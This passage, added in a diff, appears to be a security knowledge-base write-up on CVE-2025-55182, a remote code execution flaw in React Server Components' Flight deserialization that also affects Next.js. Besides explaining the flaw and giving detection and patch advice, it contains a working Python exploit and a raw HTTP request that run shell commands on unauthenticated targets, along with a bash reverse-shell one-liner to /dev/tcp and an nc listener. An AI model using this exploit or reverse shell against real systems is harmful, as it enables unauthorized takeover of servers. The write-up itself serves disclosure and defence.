@@ -1,0 +1,73 @@
+React Server Components exchange data with Server Functions using the Flight protocol. Incoming replies are deserialized by `decodeReplyFromBusboy` in the `react-server-dom-webpack`, `react-server-dom-turbopack` and `react-server-dom-parcel` packages. Chunk references are resolved with property lookups that follow the JavaScript prototype chain, because the vulnerable code relies on the `hasOwnProperty` method inherited from the object being traversed:
+// ReactFlightReplyServer.js - the ownership check is itself a lookup
+// on an attacker-controlled object, so it can be shadowed
+value.hasOwnProperty(i) && hasOwnProperty.call(value, i)
+An attacker can shadow this property with a malicious reference and walk the prototype chain with outlined model references such as `$1:__proto__:then` or `$1:constructor:constructor`, eventually reaching the JavaScript `Function` constructor and getting attacker-controlled code compiled and awaited during deserialization.
+The patched version guards every property hop with a direct `hasOwnProperty.call(value, i)` check, skips inherited properties, handles explicit `__proto__` keys in parsed models, and moves the response back-pointer behind a `Symbol()`-keyed slot that JSON can not name.
+Wiz reported that 39% of cloud environments contained a vulnerable React or Next.js instance, and exploitation attempts were observed in the wild as early as December 5, 2025, primarily against internet-facing Next.js applications.
+The vulnerability (CVE-2025-55182) affects React 19 versions of the `react-server-dom-*` packages, and every framework bundling them: Next.js, Waku, RedwoodSDK, React Router RSC, the Vite RSC plugin and the Parcel RSC plugin.
+Next.js inherits the flaw through its App Router implementation of the Flight protocol. CVE-2025-66478 was initially assigned to Next.js, then rejected as a duplicate of CVE-2025-55182.
+Stable Next.js 13.x and 14.x releases, Pages Router applications and the Edge Runtime are not affected. Later Next.js updates (14.2.35, 15.0.8, 15.1.12, 15.2.9, 15.3.9, 15.4.11, 15.5.10, 16.0.11, 16.1.5) also cover the follow-up vulnerabilities listed in [Related CVEs](#related-cves).
+An attacker only needs network access to any Server Function endpoint of the application. No valid action ID, session or authentication is required.
+When a browser calls a Server Function, the arguments are serialized with the Flight protocol and POSTed to the server as a `multipart/form-data` body. Each form field is a model parsed by the server, and strings starting with `$` are directives:
+* `$@<id>` - reference to the raw Chunk object instead of its resolved value
+* `$B<id>` - blob lookup, resolved with `response._formData.get(response._prefix + id)`
+* `$<id>:<path>` - outlined model reference, e.g. `$1:__proto__:then`, resolved by walking the properties of chunk 1
+Because chunk objects are thenables, the deserialized reply is awaited by the framework:
+Chunk.prototype.then = function (resolve, reject) {
+    switch (this.status) {
+    case "resolved_model":
+        initializeModelChunk(this);
+    }
+};
+1. The attacker sends a `multipart/form-data` POST request with a `Next-Action` header set to any value.
+2. Field `1` contains the string `"$@0"`, which resolves to the raw Chunk object for id 0, a genuine Chunk instance whose inherited members can be harvested.
+3. Field `0` is a forged plain object indistinguishable from a real chunk: its `then` key references `$1:__proto__:then` (Chunk.prototype.then), its `status` is set to `resolved_model`, and its `_response` property forges the internal response with a controlled `_prefix` and a `_formData.get` pointing to `$1:constructor:constructor` (the Function constructor).
+4. The framework awaits the forged thenable, which re-enters `initializeModelChunk`, parses the forged `value` JSON `{"then": "$B0"}` and resolves the `$B` blob directive by calling `response._formData.get(response._prefix + "0")`.
+5. Because `_formData.get` is the Function constructor, the call becomes `Function("return process.mainModule.require('child_process').execSync('id').toString(); // 0")`, compiling attacker-controlled JavaScript that the promise machinery immediately invokes.
+Everything happens during deserialization, before the requested Server Action is validated in `getActionModIdOrError`, which is why any `Next-Action` value is sufficient.
+import json
+import requests
+target = "http://10.10.10.10:3000"
+crafted_chunk = {
+    "then": "$1:__proto__:then",
+    "status": "resolved_model",
+    "reason": -1,
+    "value": '{"then": "$B0"}',
+    "_response": {
+        "_prefix": "return process.mainModule.require('child_process').execSync('id').toString(); // ",
+        "_formData": {
+            "get": "$1:constructor:constructor",
+        },
+    },
+files = {
+    "0": (None, json.dumps(crafted_chunk)),
+    "1": (None, '"$@0"'),
+r = requests.post(target, headers={"Next-Action": "x"}, files=files)
+print(r.text)
+The equivalent raw HTTP request for Burp Repeater:
+POST / HTTP/1.1
+Host: 10.10.10.10:3000
+Next-Action: x
+Content-Type: multipart/form-data; boundary=------------------------boundary
+--------------------------boundary
+Content-Disposition: form-data; name="0"
+{"then": "$1:__proto__:then", "status": "resolved_model", "reason": -1, "value": "{\"then\": \"$B0\"}", "_response": {"_prefix": "return process.mainModule.require('child_process').execSync('id').toString(); // ", "_formData": {"get": "$1:constructor:constructor"}}}
+Content-Disposition: form-data; name="1"
+"$@0"
+--------------------------boundary--
+Replace the `_prefix` value with a reverse shell one-liner and catch it with a listener:
+return process.mainModule.require('child_process').exec('bash -c "bash -i >& /dev/tcp/10.10.10.10/4444 0>&1"'); //
+nc -lvnp 4444
+On Windows targets, replace the command with an equivalent `powershell.exe` reverse shell.
+* Fingerprint the dependency tree of the application:
+    npm ls react-server-dom-webpack react-server-dom-turbopack react-server-dom-parcel
+* Scan with the [nuclei template](https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/main/http/cves/2025/CVE-2025-55182.yaml):
+    nuclei -u http://10.10.10.10:3000 -t http/cves/2025/CVE-2025-55182.yaml
+* Look for unauthenticated POST requests to Server Function endpoints carrying a `Next-Action` header and a `multipart/form-data` body containing `$@`, `$B` or `__proto__` references.
+* Look for unexpected child processes (`sh`, `bash`, `cmd.exe`, `powershell.exe`) spawned by the Node.js runtime, anomalous outbound connections, modified `authorized_keys` files, new accounts and RMM tools such as MeshAgent, as observed in post-exploitation activity.
+* Upgrade the `react-server-dom-*` packages to a patched version (see [Affected versions](#affected-versions)), then rebuild and redeploy: clear caches with `npm cache clean --force`, remove `node_modules` and run `npm ci` to guarantee reproducible builds with fixed versions.
+* For frameworks bundling RSC (Next.js, Waku, RedwoodSDK, React Router RSC, the Vite and Parcel RSC plugins), update the framework itself so it pulls the fixed packages.
+* Web Application Firewall rules can be applied as a temporary measure, but exploitation requires only a single POST request and should not be considered mitigated by WAF rules alone.
+* Monitor for shell processes spawned by the application runtime and alert on anomalous outbound connections.
+The React2Shell disclosure was followed by additional vulnerabilities in the same deserialization code path.
